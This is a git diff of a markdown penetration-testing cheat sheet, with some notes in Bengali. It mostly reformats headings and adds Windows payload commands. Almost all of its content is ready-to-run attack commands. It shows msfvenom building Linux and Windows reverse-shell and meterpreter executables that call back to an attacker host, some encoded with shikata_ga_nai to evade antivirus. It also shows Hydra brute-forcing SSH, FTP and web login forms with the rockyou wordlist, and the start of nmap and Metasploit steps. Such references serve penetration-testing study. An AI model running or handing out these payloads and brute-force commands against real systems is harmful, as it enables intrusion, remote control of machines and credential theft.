@@ -325,7 +325,7 @@ john --wordlist=/usr/share/wordlists/rockyou.txt --min-length=8 --max-length=12 
 
 # Msfvenom Payloads Making 
 
-## 1. Linux ##
+## 1. Linux 
 
 ```bash
 msfvenom -l payloads
@@ -337,18 +337,18 @@ msfvenom -l payloads | gerp linux
 msfvenom -p linux/x86/shell/reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform linux -a x86 -f elf -o virus.elf
 ```
 
-## With Encoders ##
+#### 1.1 With Encoders 
 
 ```bash
 msfvenom -p linux/x86/shell/reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform linux -a x86 -f elf -e x86/shikata_ga_nai -o viirus_encoders.elf
 ```
-## Iteration Value Add ##
+#### 1.2 Iteration Value Add 
 
 ```bash
 msfvenom -p linux/x86/shell/reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform linux -a x86 -f elf -e x86/shikata_ga_nai -i 10000 -o viirus_encoders_iteration.elf
 ```
 
-## 2. Windows ##
+## 2. Windows 
 
 ```bash
 msfvenom -l payloads
@@ -357,21 +357,28 @@ msfvenom -l payloads
 msfvenom -l payloads | gerp  windows
 ```
 ```bash
-msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform windows -a x64 -f exe -o windows.exe
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform windows -a x64 -f exe  -o windows.exe
+```
+#### 2.1 With Encoders 
+```bash
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform windows -a x64 -f exe -e x86/shikata_ga_nai -o windows.exe
+```
+#### 2.2 Iteration Value Add 
+```bash
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.142.128 LPORT=4444 --platform windows -a x64 -f exe -e x86/shikata_ga_nai -i 10000 -o windows.exe
 ```
 
+# Brute Force Attack 
 
-## Brute Force Attack ##
+## 1. Hydra 
 
-## 1. Hydra ##
-
-## 1. Basic Command Syntax ##
+#### 1. Basic Command Syntax
 
 ```bash
 hydra [OPTIONS] <target_ip_or_domain> <protocol>
 ```
-## 2. SSH (Single User, Password List) ##
-SSH (একটি ইউজারনেম ও পাসওয়ার্ড লিস্ট)
+#### 1.2 SSH (Single User, Password List) 
+`SSH (একটি ইউজারনেম ও পাসওয়ার্ড লিস্ট)`
 
 ```bash
 hydra -l admin -P /usr/share/wordlists/rockyou.txt -t 4 192.168.142.129 ssh
@@ -380,8 +387,8 @@ hydra -l admin -P /usr/share/wordlists/rockyou.txt -t 4 192.168.142.129 ssh
 hydra -l admin -P /usr/share/wordlists/rockyou.txt -t 4 ssh://192.168.142.129 
 ```
 
-## 3. FTP (Username List & Password List) ##
-FTP (ইউজারনেম লিস্ট ও পাসওয়ার্ড লিস্ট)
+#### 1.3. FTP (Username List & Password List) 
+`FTP (ইউজারনেম লিস্ট ও পাসওয়ার্ড লিস্ট)`
 
 ```bash
 hydra -L usernames.txt -P passwords.txt 192.168.142.129 ftp
@@ -390,9 +397,9 @@ hydra -L usernames.txt -P passwords.txt 192.168.142.129 ftp
 hydra -L usernames.txt -P passwords.txt ftp://192.168.142.129 
 ```
 
-## 4. HTTP POST Form (Web Login Page) ##
-HTTP POST Form (ওয়েব লগইন পেজ)
-এর জন্য লগইন পাথ, রিকোয়েস্ট বডি (^USER^ এবং ^PASS^ ব্যবহার করে) এবং ভুল লগইনে যে এরর মেসেজ আসে তা উল্লেখ করতে হয়
+## 1.4 HTTP POST Form (Web Login Page) 
+`HTTP POST Form (ওয়েব লগইন পেজ)
+এর জন্য লগইন পাথ, রিকোয়েস্ট বডি (^USER^ এবং ^PASS^ ব্যবহার করে) এবং ভুল লগইনে যে এরর মেসেজ আসে তা উল্লেখ করতে হয়`
 
 ```bash
 hydra -l admin -P passwords.txt example.com http-post-form "/login.php:user=^USER^&pass=^PASS^:Invalid credentials"
@@ -401,7 +408,7 @@ hydra -l admin -P passwords.txt example.com http-post-form "/login.php:user=^USE
 hydra -l admin -P /usr/share/wordlists/rockyou.txt 127.0.0.1 -s 8080 http-post-form "/j_acegi_security_check:j_username=^USER^&j_password=^PASS^:Invalid username or password"
 ```
 
-## 2. Metasploit Framwork ##
+## 2. Metasploit Framwork 
 
 ```bash
 nmap -sV -p 21 192.168.142.129
